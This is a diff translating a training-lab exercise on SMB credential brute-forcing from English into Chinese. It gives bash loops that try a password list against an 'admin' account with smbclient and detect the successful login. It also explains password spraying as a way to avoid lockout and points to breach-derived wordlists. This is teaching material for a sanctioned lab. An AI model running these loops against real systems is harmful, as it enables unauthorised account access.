@@ -1,46 +1,46 @@
-# Exercise 3.2: Multiple Credential Testing
+# 练习 3.2：多凭据测试
 
-## Before You Begin
+## 开始之前
 
-In Exercise 3.1, you tested a single username-password pair. That worked because the password was obvious. In practice, you rarely guess the right password on the first try. this exercise teaches you to script multiple password tests using bash loops; a skill that applies to any protocol, not just SMB.
+在练习 3.1 中，你测试了单个用户名-口令对。之所以奏效，是因为那个口令很明显。在实践中，你很少第一次就猜中正确的口令。本次练习教你用 bash 循环来编写多口令测试脚本；这项技能适用于任何协议，而不只是 SMB。
 
-Your VPN must be connected and your terminal open. You should be comfortable with the `smbclient` syntax from Exercise 3.1 before continuing.
+你的 VPN 必须已连接，终端已打开。在继续之前，你应当已经熟悉练习 3.1 中的 `smbclient` 语法。
 
-## Scenario
+## 场景
 
-Manual testing in Exercise 3.1 worked, but testing one password at a time is impractical when you have a list of common passwords to try. James Mitchell, the IT Director at FinanceCorp, wants you to demonstrate a faster approach. The target has an SMB share called "private" that requires authentication. Your job is to find valid credentials by testing a list of common passwords against the known username `admin`.
+练习 3.1 中的手动测试奏效了，但当你有一份常见口令列表要尝试时，一次只测一个口令并不实际。FinanceCorp 的 IT 总监 James Mitchell 想让你演示一种更快的方法。目标上有一个名为 “private” 的 SMB 共享需要认证。你的任务是通过针对已知用户名 `admin` 测试一份常见口令列表，找出有效凭据。
 
-## Your Objectives
+## 你的目标
 
-- Test multiple passwords against the SMB service using a bash loop
-- Write bash scripts that automate credential testing
-- Identify valid credentials from the output of multiple attempts
-- Authenticate with the discovered credentials and capture the flag
+- 使用 bash 循环针对 SMB 服务测试多个口令
+- 编写使凭据测试自动化的 bash 脚本
+- 从多次尝试的输出中识别有效凭据
+- 使用发现的凭据认证并获取 Flag
 
 ---
 
-## Background: Scaling Up: From One Test to Many
+## 背景：扩大规模：从一次测试到多次测试
 
-In Exercise 3.1, you tested one username and one password. That is fine for a single guess, but real engagements require testing dozens or hundreds of candidates. There are three distinct strategies for credential attacks, and understanding the differences matters:
+在练习 3.1 中，你测试了一个用户名和一个口令。对单次猜测来说这没问题，但真实项目需要测试几十个或几百个候选。凭据攻击有三种截然不同的策略，理解它们之间的差异很重要：
 
-**Brute force**: test many passwords against a single user account. Brute force is the most direct approach, but it carries the highest risk. If the target has an account lockout policy, your target account gets locked after a handful of failures.
+**暴力破解**：针对单个用户账户测试许多口令。暴力破解是最直接的方法，但风险最高。如果目标有账户锁定策略，你的目标账户在几次失败后就会被锁定。
 
-**Password spraying**: test one password against many user accounts. Spraying is safer because you spread your attempts across accounts. If the lockout threshold is 5 failures per account, you can test 4 passwords per account without triggering a lockout. Password spraying is the preferred technique in most real engagements.
+**口令喷洒**：用一个口令测试许多用户账户。喷洒更安全，因为你把尝试分散到多个账户上。如果锁定阈值是每个账户 5 次失败，你可以在每个账户上测试 4 个口令而不触发锁定。口令喷洒是大多数真实项目中的首选技术。
 
-**Credential stuffing**: test username:password pairs from leaked databases. If a user reused a password from a previous breach, this finds it. You are not guessing; you are replaying known credentials from other sites.
+**撞库**：测试来自泄露数据库的用户名:口令对。如果用户在之前的数据泄露中复用了口令，这就能找出来。你不是在猜测；你是在重放来自其他站点的已知凭据。
 
-Account lockout policies are the primary defense against brute force attacks. Many systems lock an account after N failed attempts (commonly 3 to 5) for a set duration. Password spraying avoids this by never testing more than a few passwords per account. Always consider lockout policies before running any credential attack.
+账户锁定策略是对抗暴力破解攻击的主要防御。许多系统在 N 次失败尝试后（通常是 3 到 5 次）将账户锁定一段设定的时间。口令喷洒通过每个账户从不测试超过几个口令来避开这一点。在运行任何凭据攻击之前，始终要考虑锁定策略。
 
-For this exercise, you are performing a vertical brute force: many passwords against one known user (`admin`). The lab environment does not enforce account lockout, so you can test freely.
+对于本次练习，你执行的是纵向暴力破解：针对一个已知用户（`admin`）测试许多口令。实验环境不强制账户锁定，所以你可以自由测试。
 
-## Tool Primer: Bash `for` Loop for Credential Testing
+## 工具入门：用于凭据测试的 Bash `for` 循环
 
-Bash `for` loops let you repeat a command with different values; in this case, different passwords. You already know the `smbclient` syntax from Exercise 3.1. Now you wrap it in a loop.
+Bash `for` 循环让你用不同的值重复执行命令；在这里就是不同的口令。你在练习 3.1 中已经了解 `smbclient` 语法。现在你把它包进一个循环。
 
-**Basic syntax:**
+**基本语法：**
 
-!!! kali "Loop through passwords against IPC$"
-    The loop iterates through a hardcoded list of passwords, echoing each attempt and feeding it to smbclient.
+!!! kali "针对 IPC$ 循环遍历口令"
+    这个循环遍历一份硬编码的口令列表，回显每次尝试，并把它送入 smbclient。
 
     ```bash
     for pass in password admin admin123 password123 123456; do
@@ -49,20 +49,20 @@ Bash `for` loops let you repeat a command with different values; in this case, d
     done
     ```
 
-    Watch for any attempt that does not return `NT_STATUS_LOGON_FAILURE`; that is your valid password.
+    留意任何不返回 `NT_STATUS_LOGON_FAILURE` 的尝试；那就是你的有效口令。
 
-Here is what each component does:
+每个组成部分的作用如下：
 
-- `for pass in ...`: the loop iterates through each word after `in`, storing the current word in the variable `pass`
-- `smbclient //<target_ip>/IPC$`: attempts an SMB connection to the IPC$ share, which every Windows machine exposes. You use IPC$ to test credentials without needing to know a specific share name
-- `-U "admin%$pass"`: passes the username and password in `user%password` format. The `$pass` variable is replaced with the current password from the loop
-- `-c 'exit'`: tells smbclient to disconnect immediately after authenticating. You only care whether the login succeeded, not about browsing files
-- `2>&1`: redirects stderr to stdout so you can capture all output, including error messages like `NT_STATUS_LOGON_FAILURE`
+- `for pass in ...`：循环遍历 `in` 之后的每个词，把当前词存入变量 `pass`
+- `smbclient //<target_ip>/IPC$`：尝试与 IPC$ 共享建立 SMB 连接，每台 Windows 机器都暴露该共享。你使用 IPC$ 来测试凭据，而无需知道具体的共享名
+- `-U "admin%$pass"`：以 `user%password` 格式传递用户名和口令。`$pass` 变量会被替换为循环中的当前口令
+- `-c 'exit'`：告诉 smbclient 在认证后立即断开。你只关心登录是否成功，而不关心浏览文件
+- `2>&1`：把 stderr 重定向到 stdout，以便捕获所有输出，包括像 `NT_STATUS_LOGON_FAILURE` 这样的错误消息
 
-**Improved version with success detection:**
+**带成功检测的改进版本：**
 
-!!! kali "Loop with automatic success detection"
-    Adding a `grep` check turns the raw output into a clear pass or fail verdict per password.
+!!! kali "带自动成功检测的循环"
+    加入 `grep` 检查，可以把原始输出变成每个口令清晰的通过或失败判定。
 
     ```bash
     for pass in password admin admin123 password123 123456; do
@@ -75,12 +75,12 @@ Here is what each component does:
     done
     ```
 
-    The improved loop version captures the smbclient output into a variable and checks it for the `NT_STATUS_LOGON_FAILURE` string. If that string is present, the login failed. If it is absent, the login succeeded. The `grep -q` flag suppresses output; grep just sets the exit code, and the `if` statement checks it.
+    改进后的循环版本把 smbclient 的输出捕获到变量中，并检查其中是否包含 `NT_STATUS_LOGON_FAILURE` 字符串。如果该字符串存在，登录失败。如果不存在，登录成功。`grep -q` 标志会抑制输出；grep 只设置退出码，而 `if` 语句检查它。
 
-**Reading passwords from a file:**
+**从文件读取口令：**
 
-!!! kali "Read passwords from a file"
-    For larger lists, drive the loop from a file instead of an inline word list.
+!!! kali "从文件读取口令"
+    对于更大的列表，用文件驱动循环，而不是内联词表。
 
     ```bash
     while read pass; do
@@ -89,24 +89,24 @@ Here is what each component does:
     done < passwords.txt
     ```
 
-    The file-reading version uses `while read` to process a file line by line. The `||` operator is a shortcut that means "if the previous command failed (grep did not find the failure string), run the next command." In plain English: if there is no logon failure, print the credentials as valid.
+    读取文件的版本使用 `while read` 逐行处理文件。`||` 运算符是一种简写，意思是 “如果前一条命令失败（grep 没有找到失败字符串），就运行下一条命令”。用直白的话说：如果没有登录失败，就把这对凭据打印为有效。
 
 ---
 
-## Walkthrough
+## 操作步骤
 
-### Step 1: Launch the Exercise
+### 第 1 步：启动练习
 
-Open the platform in your browser and start the exercise environment.
+在浏览器中打开平台并启动练习环境。
 
-- Navigate to **Exercises** and locate the Multiple Credential Testing lab
-- Click **Launch** and wait for the status to change to **Running**
-- Note the **target IP** displayed in the Active Lab View
+- 导航到 **练习** 并找到 “多凭据测试” 实验
+- 点击**启动**，等待状态变为**运行中**
+- 记下活动实验视图中显示的**目标 IP**
 
-### Step 2: Create a Password List
+### 第 2 步：创建口令列表
 
-!!! kali "Create the password list"
-    Rather than typing passwords directly into the loop, create a file containing common passwords. Run this command in your terminal:
+!!! kali "创建口令列表"
+    与其把口令直接输入到循环里，不如创建一个包含常见口令的文件。在你的终端中运行以下命令：
 
     ```bash
     cat > passwords.txt << 'EOF'
@@ -121,12 +121,12 @@ Open the platform in your browser and start the exercise environment.
     EOF
     ```
 
-    The heredoc creates a file called `passwords.txt` with eight common passwords, one per line. In a real engagement, your password list would be much larger, but eight entries are enough to demonstrate the technique.
+    heredoc 会创建一个名为 `passwords.txt` 的文件，其中有八个常见口令，每行一个。在真实项目中，你的口令列表会大得多，但八个条目足以演示这项技术。
 
-### Step 3: Run the Credential Testing Loop
+### 第 3 步：运行凭据测试循环
 
-!!! kali "Run the credential testing loop"
-    Now run the improved loop with success detection. Replace `<target_ip>` with the IP from the Active Lab View:
+!!! kali "运行凭据测试循环"
+    现在运行带成功检测的改进版循环。把 `<target_ip>` 替换为活动实验视图中的 IP：
 
     ```bash
     for pass in $(cat passwords.txt); do
@@ -139,11 +139,11 @@ Open the platform in your browser and start the exercise environment.
     done
     ```
 
-    Most lines report a failure; one line reports success for the valid password.
+    大多数行会报告失败；有一行会报告有效口令的成功。
 
-### Step 4: Review the Output
+### 第 4 步：查看输出
 
-Watch the terminal as the loop runs. Most lines show `[-] Failed`, indicating invalid passwords. One line shows `[+] SUCCESS` for the password `admin123`. Your output should look similar to this:
+循环运行时观察终端。大多数行显示 `[-] Failed`，表示口令无效。有一行显示 `[+] SUCCESS`，对应口令 `admin123`。你的输出应当与下面类似：
 
 ```
 [-] Failed: admin / password
@@ -156,23 +156,23 @@ Watch the terminal as the loop runs. Most lines show `[-] Failed`, indicating in
 [-] Failed: admin / qwerty
 ```
 
-The valid credentials are `admin` / `admin123`.
+有效凭据是 `admin` / `admin123`。
 
-### Step 5: Authenticate to the Private Share
+### 第 5 步：认证到 private 共享
 
-!!! kali "Authenticate with the discovered credentials"
-    Use the discovered credentials to connect to the "private" share:
+!!! kali "使用发现的凭据进行认证"
+    使用发现的凭据连接到 “private” 共享：
 
     ```bash
     smbclient //<target_ip>/private -U admin%admin123
     ```
 
-    You should see the `smb: \>` prompt, confirming successful authentication.
+    你应该会看到 `smb: \>` 提示符，确认认证成功。
 
-### Step 6: Download the Flag
+### 第 6 步：下载 Flag
 
-!!! kali "List and download the flag file"
-    List the contents of the share and download the flag file:
+!!! kali "列出并下载 Flag 文件"
+    列出共享的内容并下载 Flag 文件：
 
     ```
     smb: \> ls
@@ -180,34 +180,34 @@ The valid credentials are `admin` / `admin123`.
     smb: \> exit
     ```
 
-    The `flag.txt` file lands in your current working directory on Kali.
+    `flag.txt` 文件会落到你在 Kali 上的当前工作目录中。
 
-### Step 7: Read the Flag
+### 第 7 步：读取 Flag
 
-!!! kali "Read the downloaded flag"
-    Back at your terminal, read the downloaded file:
+!!! kali "读取下载的 Flag"
+    回到终端，读取下载的文件：
 
     ```bash
     cat flag.txt
     ```
 
-    The flag is in `OCR{<flag_here>}` format.
+    Flag 的格式为 `OCR{<flag_here>}`。
 
-    Paste this into the **Submit Flag** form on the platform and click **Submit**.
+    把它粘贴到平台上的**提交 Flag**表单中并点击**提交**。
 
 ---
 
-### Record Your Findings
+### 记录你的发现
 
-> **Password list used:**
+> **使用的口令列表：**
 >
 > ```
 > (paste the contents of your passwords.txt here)
 > ```
 >
-> **Test results:**
+> **测试结果：**
 >
-> | Password Tested | Result (Success/Failure) |
+> | 测试的口令 | 结果（成功/失败） |
 > |-----------------|--------------------------|
 > |                 |                          |
 > |                 |                          |
@@ -218,42 +218,42 @@ The valid credentials are `admin` / `admin123`.
 > |                 |                          |
 > |                 |                          |
 >
-> **Discovered credentials:** ___________________________
+> **发现的凭据：** ___________________________
 >
-> **How to submit:** enter the flag on the exercise page exactly as you recovered it, keeping the `OCR{...}` wrapper.
+> **如何提交：**在练习页面上按你恢复 Flag 时的原样输入，保留 `OCR{...}` 外层包裹。
 >
-> **Flag:** ___________________________
+> **Flag：** ___________________________
 
 ---
 
-## Analysis Questions
+## 分析问题
 
-Take a moment to think through these questions. They reinforce concepts you will need in later exercises.
+花点时间思考这些问题。它们会强化你在后续练习中需要的概念。
 
-**1. You tested 8 passwords against one user. If FinanceCorp had an account lockout policy of 5 failed attempts, what would have happened?**
+**1. 你针对一个用户测试了 8 个口令。如果 FinanceCorp 有 5 次失败尝试的账户锁定策略，会发生什么？**
 
-??? note "Reveal Answer"
+??? note "显示答案"
 
-    The account would have been locked out after the 5th failed attempt. Your loop would continue testing the remaining passwords, but every attempt after lockout would fail regardless of whether the password was correct. You would need to wait for the lockout timer to expire or try a different approach entirely. The lockout risk is why password spraying (one password across many users) is preferred in real engagements.
+    账户会在第 5 次失败尝试后被锁定。你的循环会继续测试剩余的口令，但锁定后的每次尝试都会失败，无论口令是否正确。你需要等待锁定计时器到期，或者完全换一种方法。锁定风险正是真实项目中首选口令喷洒（一个口令跨多个用户）的原因。
 
-**2. Your bash loop tests passwords sequentially. How could you make the test faster?**
+**2. 你的 bash 循环按顺序测试口令。你怎样才能让测试更快？**
 
-??? note "Reveal Answer"
+??? note "显示答案"
 
-    You could run multiple smbclient connections in parallel using background processes (`&`) or tools like `xargs -P`. However, faster testing generates more network noise and increases the risk of triggering account lockout or intrusion detection systems. Dedicated tools like CrackMapExec (Exercise 3.3) handle parallelism automatically and provide cleaner output than hand-written bash.
+    你可以使用后台进程（`&`）或像 `xargs -P` 这样的工具并行运行多个 smbclient 连接。然而，更快的测试会产生更多网络噪声，并增加触发账户锁定或入侵检测系统的风险。像 CrackMapExec（练习 3.3）这样的专用工具会自动处理并行，并提供比手写 bash 更清晰的输出。
 
-**3. You created a custom password list with 8 entries. Where would you find larger, more complete wordlists for a real engagement?**
+**3. 你创建了一份包含 8 个条目的自定义口令列表。在一次真实项目中，你会在哪里找到更大、更完整的字典？**
 
-??? note "Reveal Answer"
+??? note "显示答案"
 
-    Kali Linux includes wordlists at `/usr/share/wordlists/`: most notably `rockyou.txt`, which contains roughly 14 million passwords from a real data breach. SecLists (available on GitHub) provides categorized password lists organized by type, length, and context. You can also create custom lists based on the target organization's name, year, and common patterns (e.g., `FinanceCorp2024`, `Finance2024#`).
+    Kali Linux 在 `/usr/share/wordlists/` 中提供了字典：最著名的是 `rockyou.txt`，其中包含来自一次真实数据泄露的大约 1,400 万个口令。SecLists（可在 GitHub 上获取）提供了按类型、长度和上下文分类整理的口令列表。你还可以根据目标组织的名称、年份和常见模式创建自定义列表（例如 `FinanceCorp2024`、`Finance2024#`）。
 
 ---
 
-## Key Takeaways
+## 关键要点
 
-- Bash `for` loops automate repetitive credential testing across any protocol
-- Success detection works by checking for the absence of `NT_STATUS_LOGON_FAILURE` in the smbclient output
-- Custom password lists should include defaults, keyboard patterns, and company-specific guesses
-- Account lockout policies are the primary defense against brute force; always consider them before testing
-- Bash loops work, but they are slow and fragile. The next exercise introduces CrackMapExec; a purpose-built tool that handles SMB brute force faster, with better output, and native SMBv2/v3 support
+- Bash `for` 循环可跨任何协议自动化重复的凭据测试
+- 成功检测通过检查 smbclient 输出中是否缺少 `NT_STATUS_LOGON_FAILURE` 来实现
+- 自定义口令列表应包含默认口令、键盘模式和公司特定的猜测
+- 账户锁定策略是对抗暴力破解的主要防御；测试前务必考虑它们
+- Bash 循环可行，但速度慢且脆弱。下一个练习引入 CrackMapExec；一个专用工具，能更快地完成 SMB 暴力破解，输出更好，并原生支持 SMBv2/v3
